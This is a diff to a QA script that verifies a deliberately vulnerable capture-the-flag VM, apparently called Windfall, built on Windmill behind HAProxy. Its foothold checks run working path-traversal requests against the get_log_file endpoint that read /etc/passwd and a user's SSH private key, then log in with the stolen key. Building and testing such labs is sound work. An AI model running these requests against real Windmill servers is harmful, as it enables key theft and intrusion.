@@ -2,7 +2,7 @@
 # Windfall — pre-submission verification (run on the VM, as root, after the reboot
 # that follows 'make harden'). One FAIL means the image is not ready.
 #
-# Every HTTP check goes through nginx on :80 with the real Host header, i.e. the
+# Every HTTP check goes through HAProxy on :80 with the real Host header, i.e. the
 # same interface a player uses — not straight to Windmill on loopback.
 
 set -uo pipefail
@@ -20,9 +20,9 @@ note() { echo -e " ${YELLOW}NOTE${NC}  $1"; }
 
 DEV="$DEV_USER"; DEV_HOME="/home/$DEV"
 BASE="http://127.0.0.1"
-# Depth matters: Windmill's log dir is /tmp/windmill/logs (3 levels), and nginx returns
-# 400 for any path - encoded or not - that climbs above the URL root (> 5 levels for
-# /api/w/<ws>/jobs_u/get_log_file/). Working window: 3..5. Measured, see QA-05.
+# Windmill's log dir is /tmp/windmill/logs (3 levels), so >= 3 "../" reach /. HAProxy
+# forwards the path untouched, so any depth works; 4 is used for the main checks and
+# 6 (the public tools' hard-coded depth) has its own check below (QA-05).
 UP='..%2f..%2f..%2f..%2f'
 LOGF="$BASE/api/w/$WM_WORKSPACE/jobs_u/get_log_file"
 enc() { sed 's#^/##; s#/#%2f#g' <<< "$1"; }
@@ -61,7 +61,7 @@ chk "developer can read user.txt"            sudo -u "$DEV" cat "$DEV_HOME/user.
 chk "flags differ"                           bash -c "[[ \$(cat $DEV_HOME/user.txt) != \$(cat /root/root.txt) ]]"
 
 sect "Services and exposure"
-for s in nginx windmill postgresql ssh; do chk "$s active and enabled" bash -c "systemctl is-active --quiet $s && systemctl is-enabled --quiet $s"; done
+for s in haproxy windmill postgresql ssh; do chk "$s active and enabled" bash -c "systemctl is-active --quiet $s && systemctl is-enabled --quiet $s"; done
 chk "windmill runs as '$WM_USER'"            bash -c "[[ \$(systemctl show windmill -p User --value) == $WM_USER ]]"
 chk "external TCP listeners are exactly 22,80" \
     bash -c "[[ \$(ss -tlnH | awk '{print \$4}' | grep -Ev '^(127\.|\[::1\]|\[::ffff:127\.)' | sed 's/.*://' | sort -un | tr '\n' ,) == 22,80, ]]"
@@ -75,10 +75,11 @@ chk "SSH: root login disabled (effective)"   bash -c "sshd -T | grep -qx 'permit
 
 sect "Foothold (intended)"
 chk "Windmill reports v$WM_VERSION"          bash -c "curl -sf -H 'Host: $BOX_FQDN' $BASE/api/version | grep -q '${WM_VERSION//./\\.}'"
-chk "traversal reads /etc/passwd via nginx"  bash -c "curl -sf -H 'Host: $BOX_FQDN' '$LOGF/${UP}etc%2fpasswd' | grep -q '^root:'"
+chk "traversal reads /etc/passwd via the proxy"  bash -c "curl -sf -H 'Host: $BOX_FQDN' '$LOGF/${UP}etc%2fpasswd' | grep -q '^root:'"
 chk "traversal reveals $DEV"                 bash -c "curl -sf -H 'Host: $BOX_FQDN' '$LOGF/${UP}etc%2fpasswd' | grep -q '^$DEV:'"
-note "literal ../ x3 via nginx -> HTTP $(curl -s --path-as-is -o /dev/null -w '%{http_code}' -H "Host: $BOX_FQDN" "$LOGF/../../../etc/passwd") (200 = encoding not needed; record in QA)"
-note "deep ..%2f x8 via nginx -> HTTP $(curl -s -o /dev/null -w '%{http_code}' -H "Host: $BOX_FQDN" "$LOGF/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd") (400 expected: nginx rejects over-deep traversal)"
+chk "literal ../ (no encoding) also works"     bash -c "curl -s --path-as-is -H 'Host: $BOX_FQDN' '$LOGF/../../../etc/passwd' | grep -q '^root:'"
+chk "public-tool depth 6 (..%2F x6) works"     bash -c "curl -sf -H 'Host: $BOX_FQDN' '$LOGF/..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd' | grep -q '^root:'"
+chk "nginx not installed (HAProxy is the front end)" bash -c '! dpkg -s nginx-common 2>/dev/null | grep -q "^Status: install ok installed"' 
 chk "traversal reads $DEV id_rsa"            bash -c "curl -sf -H 'Host: $BOX_FQDN' '$LOGF/${UP}home%2f$DEV%2f.ssh%2fid_rsa' | grep -q 'PRIVATE KEY'"
 chk "stolen key logs in over SSH"            bash -c "K=\$(mktemp); curl -sf -H 'Host: $BOX_FQDN' '$LOGF/${UP}home%2f$DEV%2f.ssh%2fid_rsa' > \$K; chmod 600 \$K; ssh -i \$K -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o BatchMode=yes -o ConnectTimeout=10 $DEV@127.0.0.1 id | grep -q 'uid=.*($DEV)'; r=\$?; rm -f \$K; exit \$r"
 chk "vendor default login rejected (4xx)"          bash -c "[[ \$(curl -s -o /dev/null -w '%{http_code}' -H 'Host: $BOX_FQDN' -X POST $BASE/api/auth/login -H 'Content-Type: application/json' -d '{\"email\":\"admin@windmill.dev\",\"password\":\"changeme\"}') =~ ^4 ]]"
@@ -114,7 +115,7 @@ chk "SUID set matches the allowlist"         bash -c "[[ -z \$(comm -13 <(grep -
 chk "no file capabilities beyond ping/mtr-packet"       bash -c "[[ -z \$(getcap -r / 2>/dev/null | grep -Ev '^/usr/bin/(ping|mtr-packet) ') ]]"
 chk "no world-writable files outside tmp"    bash -c "[[ -z \$(find / -xdev -type f -perm -0002 -not -path '/tmp/*' -not -path '/var/tmp/*' 2>/dev/null) ]]"
 chk "no user crontabs"                       bash -c '[[ -z $(ls -A /var/spool/cron/crontabs 2>/dev/null) ]]'
-chk "root-owned service files not writable"  bash -c "for f in /etc/systemd/system/windmill.service /etc/windmill.env /etc/nginx/sites-available/windfall.conf /usr/local/bin/windmill; do [[ \$(stat -c %U \$f) == root ]] && ! sudo -u $DEV test -w \$f || exit 1; done"
+chk "root-owned service files not writable"  bash -c "for f in /etc/systemd/system/windmill.service /etc/windmill.env /etc/haproxy/haproxy.cfg /usr/local/bin/windmill; do [[ \$(stat -c %U \$f) == root ]] && ! sudo -u $DEV test -w \$f || exit 1; done"
 chk "sudo patched for CVE-2025-32463"        dpkg --compare-versions "$(dpkg-query -W -f='${Version}' sudo)" ge 1.9.15p5-3ubuntu5.24.04.1
 chk "OpenSSH patched for CVE-2024-6387"      dpkg --compare-versions "$(dpkg-query -W -f='${Version}' openssh-server)" ge 1:9.6p1-3ubuntu13.3
 chk "snapd not installed"                    bash -c '! dpkg -s snapd'
